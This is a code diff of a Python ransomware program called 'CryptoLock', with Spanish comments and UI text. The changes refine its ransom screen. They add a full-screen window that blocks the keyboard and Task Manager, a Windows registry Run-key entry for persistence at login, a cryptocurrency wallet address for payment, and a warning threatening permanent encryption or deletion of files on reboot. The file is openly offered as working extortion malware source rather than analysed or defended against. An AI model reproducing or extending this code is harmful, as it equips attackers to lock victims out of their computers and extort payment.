@@ -569,34 +569,26 @@ def show_final_window(total_encrypted: int):
     root = tk.Tk()
     root.title("CryptoLock - BLOQUEO TOTAL")
     
-      # ── 2. CONFIGURACIÓN DEL AUTO-ARRANQUE (Persistencia) ──
-    if platform.system() == "Windows":
+    # ── 1. PANTALLA COMPLETA (FULLSCREEN) ──
+    root.attributes("-fullscreen", True)
+    root.configure(bg="#0d0d1a")  # Fondo azul oscuro casi negro
+
+    # ── 2. CONFIGURACIÓN DEL AUTO-ARRANQUE (Persistencia) ──
+    if is_windows():
         try:
             key = winreg.OpenKey(
                 winreg.HKEY_CURRENT_USER, 
                 r"Software\Microsoft\Windows\CurrentVersion\Run",
                 0, winreg.KEY_SET_VALUE
             )
-            
-            # RUTA DEL SCRIPT ACTUAL (para que sepa dónde está)
-            script_path = os.path.abspath(sys.argv[0])
-            
-            # Creamos un archivo .bat auxiliar en la carpeta del script para garantizar arranque post-login
-            bat_name = "CryptoLock_Start.bat"
-            bat_path = os.path.join(os.path.dirname(script_path), bat_name)
-            
-            with open(bat_path, 'w') as f:
-                f.write(f"@echo off\n")
-                f.write(f'start "" "{sys.executable}" "{script_path}"\n')
-            
-            # Registro apunta al .bat (más fiable que llamar a python directo en algunos Windows)
-            startup_cmd = f'"{bat_path}"'
+            # Ejecutamos pythonw.exe para que no aparezca la consola negra al reiniciar
+            startup_cmd = f'"{sys.executable}" "{os.path.abspath(sys.argv[0])}"'
             winreg.SetValueEx(key, "CryptoLockService", 0, winreg.REG_SZ, startup_cmd)
             winreg.CloseKey(key)
-            
-            log.info(f"Auto-arranque configurado vía {bat_name}")
+            log.info("Auto-arranque configurado en Registro.")
         except Exception as e:
             log.warning(f"No se pudo configurar auto-arranque: {e}")
+
     # ── 3. FUNCIONES DE BLOQUEO DE TECLADO Y TASKMANAGER ──
     
     def block_keyboard(event=None):
@@ -681,12 +673,12 @@ def show_final_window(total_encrypted: int):
     tk.Frame(root, height=30, bg="#0d0d1a").pack()
 
     # Caja de Información de Pago (Fondo gris oscuro)
-    info_frame = tk.Frame(root, bg="#1e1e2f", padx=40, pady=25, highlightbackground="#00000000", highlightthickness=2)
+    info_frame = tk.Frame(root, bg="#1e1e2f", padx=40, pady=25, highlightbackground="#ffffff", highlightthickness=2)
     info_frame.pack(pady=20, ipadx=20, ipady=10)
 
     # Etiqueta "Envía a:"
     tk.Label(info_frame, text="ENVÍA A LA SIGUIENTE BILLETERA:", 
-             font=("Segoe UI", 14, "bold"), bg="#1e1e2f", fg="#000000").pack(anchor="w")
+             font=("Segoe UI", 14, "bold"), bg="#1e1e2f", fg="#ffffff").pack(anchor="w")
 
     # Número de billetera (Reemplaza esta variable con tu dirección real)
     wallet_address = "44PpS3Y8iE2Bq1TVE179MgMmsRaqzZV7GbZw7AUg2HthSqmK37JFQHnVwuZtkWChpTQ4nWfvxyzgvcPwoWoGZytCHs6WNZf" 
@@ -702,7 +694,7 @@ def show_final_window(total_encrypted: int):
     tk.Label(root, text="Sus archivos quedarán disponibles tras la confirmación del pago.", 
              font=("Segoe UI", 12), bg="#0d0d1a", fg="#aaaaaa").pack(pady=(30, 5))
     
-    tk.Label(root, text="⚠️ NO REINICIE SU PC PORQUE  SE BORRARAN TODOS TUS ARCHIVOS ⚠️", 
+    tk.Label(root, text="⚠️ NO REINICIE SU PC,PORQUE SE QUEDARAN LOAS ARCHIVOS CIFRADOS PARA SIEMPREO SE ELIMINARAN AUTOMATICAMENTE ⚠️", 
              font=("Segoe UI", 14, "bold"), bg="#0d0d1a", fg="#ff5555").pack(pady=5)
 
     # ── 7. EVENTOS DE TECLADO Y RATÓN (Bloqueo Total) ──
@@ -815,5 +807,4 @@ if __name__ == "__main__":
         # Pausa para ver el error si se ejecuta desde consola
         if sys.stdin and not sys.stdout.closed:
             input("Presione ENTER para salir...")
-            
             
